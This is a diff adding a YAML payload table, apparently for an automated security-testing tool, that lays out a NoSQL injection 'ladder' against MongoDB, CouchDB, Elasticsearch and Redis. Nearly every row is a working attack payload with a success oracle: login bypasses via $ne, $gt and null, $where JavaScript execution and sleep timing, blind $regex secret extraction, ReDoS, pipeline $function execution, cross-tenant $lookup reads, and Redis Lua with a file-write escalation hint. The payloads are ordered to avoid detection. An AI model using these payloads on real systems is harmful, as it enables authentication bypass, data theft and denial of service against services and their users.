@@ -1,0 +1,146 @@
+# NoSQL ladder: operator payloads first (cheapest, quietest), then type
+# confusion, then $where execution, then $regex blind extraction, then the
+# aggregation-pipeline JavaScript rung. The nosql ladder stage walks these in
+# order and stops at the first rung with a deterministic oracle.
+table: payloads/nosql_ladders
+class: nosql_injection
+kind: ladder
+checked: "2026-11-27"
+note: >-
+  Order this ladder by noise, not by power. Operator injection ($ne/$gt/$in) is
+  cheap, quiet and gives an auth bypass in one request; $where gives a banner and
+  a sleep oracle but is a full collection scan that MongoDB 8.0+ logs a warning
+  for, so it is the loud rung and belongs after the operators fail. The other
+  correction: $function and $accumulator are deprecated in 8.0 and still execute
+  (javascriptEnabled defaults to true), so a pipeline endpoint that accepts a
+  client pipeline is a live JavaScript surface even when find() is locked down.
+source: "docs/research/injection.md section 2.1-2.2 (compiled 2026-11-27); cheatsheetseries.owasp.org NoSQL Security Cheat Sheet; mongodb.com $where and configuration-options; mongodb.com $function; docs.couchdb.org _find; elastic.co scripting security; redis.io EVAL"
+rows:
+  - id: operator-ne-login
+    when: "store == mongo and surface == json_body"
+    do: "{\"username\":\"admin\",\"password\":{\"$ne\":\"\"}}"
+    oracle: "200 with a session cookie; the contradiction {\"username\":\"admin\",\"password\":{\"$eq\":\"no-such-password\"}} returns 401 with the normal error body"
+    control: "a string-cast handler returns the same 401 for both bodies, so the split between the two is the proof - a triple of wrong-password, tautology, contradiction, all 401-or-200 in the tautology only"
+    proves: "operator pass-through at the credential sink; the highest-value rung because the first matched document is usually the admin"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/NoSQL_Security_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: operator-gt-in-in
+    when: "store == mongo"
+    do: "{\"password\":{\"$gt\":\"\"}} then {\"password\":{\"$in\":[\"x\",\"y\"]}} then {\"password\":{\"$exists\":true}}"
+    oracle: "each variant that authenticates returns 200 while {\"password\":{\"$eq\":\"definitely-wrong\"}} returns 401; if all four return 401 the handler type-checks and the operator surface is closed"
+    control: "the $eq twin is the negative control in the same family: same JSON shape, same request path, returns the auth failure, so a 200 on any of the other three is operator evaluation"
+    proves: "which operators are accepted, which tells the extraction rung whether $regex is likely to work too"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/NoSQL_Security_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: operator-where-and
+    when: "store == mongo and filter_composable == true"
+    do: "{\"$and\":[{\"username\":\"admin\"},{\"password\":{\"$ne\":null}}]}"
+    oracle: "200 with a session; the twin {\"$and\":[{\"username\":\"admin\"},{\"password\":{\"$eq\":\"nope\"}}]} returns 401"
+    control: "the same body with the top-level key renamed to a non-operator ({\"and\":[...]}) returns 400 or ignores the clause, which proves the $and key itself was interpreted"
+    proves: "logical operators are honoured at the top level, so the extraction rung can wrap predicates rather than inject into a single field"
+    source: "https://www.mongodb.com/docs/manual/reference/operator/query/and/ (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: type-confusion-array
+    when: "store == mongo and surface == form_or_query"
+    do: "username=admin&password[0]=x  (then password[$ne]=x, then username=admin&username[$ne]=null)"
+    oracle: "the array form authenticates or errors differently from the string form: an array where a scalar is expected either matches a document whose password is an array, or raises a cast error naming the field"
+    control: "the scalar twin username=admin&password=x returns 401 on the same path, so a different status for the array form is the type confusion and not a random failure"
+    proves: "array-where-scalar-is-expected, the form-encoded sibling of $ne; it survives handlers that block $-prefixed keys but not bracket syntax"
+    source: "https://expressjs.com/en/4x/api.html#express.urlencoded (extended:true builds arrays and objects from bracket keys, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: type-confusion-null
+    when: "store == mongo"
+    do: "{\"username\":\"admin\",\"password\":null}"
+    oracle: "200 where {\"password\":\"wrong\"} returns 401 - a null matches documents where the field is missing or null, and MongoDB treats {field: null} as a null-or-missing match"
+    control: "{\"password\":\"\"} (empty string) returns 401 on the same endpoint, so the null match is a distinct comparison rather than an empty-value match"
+    proves: "null-vs-missing semantics as an auth bypass with no operator at all; the quietest rung in the table and the one type-checking code most often forgets"
+    source: "https://www.mongodb.com/docs/manual/tutorial/query-for-null-fields/ (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: where-banner
+    when: "store == mongo and js_enabled == true"
+    do: "{\"$where\":\"return version()\"}"
+    oracle: "documents return, and the version string appears when the query is combined with a projection or an error echo; at minimum the true/false split proves execution"
+    control: "{\"$where\":\"return false\"} returns zero documents while {\"$where\":\"return true\"} returns all, on the same collection, so the function's return value is what selects documents"
+    proves: "server-side JS executes; version() is in the sandbox, so this is a banner oracle with no blind loop"
+    source: "https://www.mongodb.com/docs/manual/reference/operator/query/where/ (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: where-timing-sleep
+    when: "store == mongo and js_enabled == true and output_reflected != true"
+    do: "{\"$where\":\"sleep(3000) || true\"} then {\"$where\":\"sleep(0) || true\"}"
+    oracle: "~3 s on the sleep(3000) body, baseline on sleep(0), both returning the same document set; the delay is per matched document, so a large collection amplifies it"
+    control: "sleep(0) and a third body with no sleep call both stay at baseline in the same keep-alive window, so the shift is the sleep and not the query cost"
+    proves: "blind timing on MongoDB with no error and no reflection; the rung to use when the find() body is accepted but the response is opaque"
+    source: "https://www.mongodb.com/docs/manual/reference/operator/query/where/ ('sleep()' listed in available functions, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: where-guard-bypass
+    when: "store == mongo and operator_blocked == true"
+    do: "{\"username\":\"admin\",\"$where\":\"this.password.length>0\"}"
+    oracle: "200 with a session while the plain {\"username\":\"admin\"} returns 401 - the $where clause is ANDed with the username filter, so it evaluates against the matched document"
+    control: "{\"username\":\"admin\",\"$where\":\"this.password.length>9999\"} returns 401, so the two $where bodies separate on the document's own field rather than on a constant"
+    proves: "the $where route past an operator denylist: a handler that blocks $ne and $gt often passes $where because it is a different key family"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/NoSQL_Security_Cheat_Sheet.html (denylist caveat: JSON.stringify includes('$') is not an operator allowlist, read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: regex-prefix-extract
+    when: "store == mongo and boolean_observed == true"
+    do: "{\"username\":\"admin\",\"password\":{\"$regex\":\"^a\"}} then ^b ... walking the prefix, then ^a. then ^aa"
+    oracle: "exactly one prefix per position returns 200; the others return 401. Length ends when ^<prefix>.$ matches, giving the full value"
+    control: "{\"$regex\":\"^\"} always matches (proves the operator is live) and {\"$regex\":\"^\\u0000\"} never matches (proves a 401 is reachable), so both ends of the oracle are bracketed before the walk"
+    proves: "blind secret extraction character by character; ~37 requests per character with a base64 alphabet, no sleep, no log warning"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/NoSQL_Security_Cheat_Sheet.html (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: regex-redos-dos
+    when: "store == mongo and timing_available == true"
+    do: "{\"username\":{\"$regex\":\"^(a+)+$\"}} with value 'aaaaaaaaaaaaaaaaaaaaaaaaaaaaaa!'"
+    oracle: "multi-second response that scales with the input length; the same request with ^a+$ returns at baseline"
+    control: "the anchored literal pattern on the identical value returns at baseline, so the stall is the nested quantifier and not the payload size"
+    proves: "ReDoS as a DoS lever on the regex engine, distinct from extraction; treat as impact, not as injection proof"
+    source: "https://cheatsheetseries.owasp.org/cheatsheets/NoSQL_Security_Cheat_Sheet.html (ReDoS note, read 2026-11-27); severity on this engine is INFERRED"
+    checked: "2026-11-27"
+  - id: couch-selector-or
+    when: "store == couch"
+    do: "POST /db/_find {\"selector\":{\"$or\":[{\"user\":\"alice\"},{\"admin\":true}]},\"fields\":[\"_id\",\"user\"]}"
+    oracle: "the docs array contains an _id outside alice's tenant; the doc count exceeds the benign selector's"
+    control: "{\"selector\":{\"user\":\"alice\"}} returns exactly one _id on the same endpoint, so the second _id is the widening"
+    proves: "selector injection on CouchDB Mango; the same $or grammar as MongoDB but a different parser and a different error text"
+    source: "https://docs.couchdb.org/en/stable/api/database/find.html (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: elastic-script-const
+    when: "store == elastic"
+    do: "{\"query\":{\"script\":{\"script\":{\"source\":\"true\"}}},\"size\":1} then the same with source \"false\""
+    oracle: "the true body returns total.value >= 1 and the false body returns total.value == 0 - a one-bit oracle that proves the script executed"
+    control: "a plain {\"query\":{\"match_all\":{}}} returns the full total on the same index, so the 0 from 'false' is the script's verdict, not an empty index"
+    proves: "inline script execution is on by default; the constant-true/false pair is the cheapest possible confirmation before a Painless payload"
+    source: "https://www.elastic.co/guide/en/elasticsearch/reference/current/modules-scripting-security.html (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: elastic-template-inject
+    when: "store == elastic"
+    do: "GET _search/template {\"id\":\"tpl\",\"params\":{\"q\":\"{{#toJson}}x{{/toJson}}\"}}"
+    oracle: "a parse error naming the rendered body, or a hit count that differs from passing q as the plain string 'x'; the template rendered the param as JSON rather than as text"
+    control: "the same request with \"q\":\"x\" returns the normal match result, so the difference is attributable to the Mustache lambda and not to the template itself"
+    proves: "search-template injection, which reaches the same script machinery through a different endpoint and is often left enabled when inline scripts are not"
+    source: "https://www.elastic.co/docs/solutions/search/search-templates (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: pipeline-function-js
+    when: "store == mongo and pipeline_reachable == true"
+    do: "{\"pipeline\":[{\"$addFields\":{\"v\":{\"$function\":{\"body\":\"function(){return version()}\",\"args\":[],\"lang\":\"js\"}}}}]}"
+    oracle: "every returned document carries v equal to the server version string; an 'Unrecognized expression' or 'scripting is disabled' error closes the rung"
+    control: "the same pipeline with $addFields v: 'canary' returns the literal in every document, proving the stage runs, so the version string is the function's output"
+    proves: "the aggregation-pipeline JavaScript surface: $function/$accumulator are deprecated in 8.0 and still execute, and an aggregation endpoint is often less filtered than find()"
+    source: "https://www.mongodb.com/docs/manual/reference/operator/aggregation/function/ - 'To use $function, you must have server-side scripting enabled (default)'"
+    checked: "2026-11-27"
+  - id: pipeline-lookup-pivot
+    when: "store == mongo and pipeline_reachable == true"
+    do: "{\"pipeline\":[{\"$lookup\":{\"from\":\"users\",\"localField\":\"owner\",\"foreignField\":\"_id\",\"as\":\"u\"}}]}"
+    oracle: "documents carry a u array populated from a collection the caller cannot read directly; a 400 naming $lookup means stages are allowlisted server-side"
+    control: "the same pipeline with from set to the caller's own collection returns only their own rows, so rows from the foreign collection are the pivot"
+    proves: "cross-collection read through a client-supplied pipeline; impact is data from another tenant, not just a wider own-tenant set"
+    source: "https://www.mongodb.com/docs/manual/reference/operator/aggregation/lookup/ (read 2026-11-27)"
+    checked: "2026-11-27"
+  - id: redis-lua-eval
+    when: "store == redis"
+    do: "EVAL \"return redis.call('config','get','dir')\" 0"
+    oracle: "an array reply with the configured directory; 'NOPERM' or 'unknown command' closes the rung and names the ACL that blocked it"
+    control: "EVAL \"return 1\" 0 returns 1 on the same connection, so a failure on the redis.call form is a permission result rather than a broken EVAL"
+    proves: "Lua reachability and nested admin-command calls; the escalation from here is CONFIG SET dir/dbfilename then SAVE, and CVE-2025-49844 means Lua is not a safe sandbox"
+    source: "https://redis.io/docs/latest/commands/eval/ ; https://nvd.nist.gov/vuln/detail/CVE-2025-49844 (read 2026-11-27)"
+    checked: "2026-11-27"
